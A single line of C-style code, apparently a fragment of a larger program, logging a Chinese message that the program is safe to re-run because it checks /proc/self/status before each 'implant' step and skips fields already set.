 	logf("  重跑安全：每次植入前会先读 /proc/self/status，已满足的字段自动跳过\n");
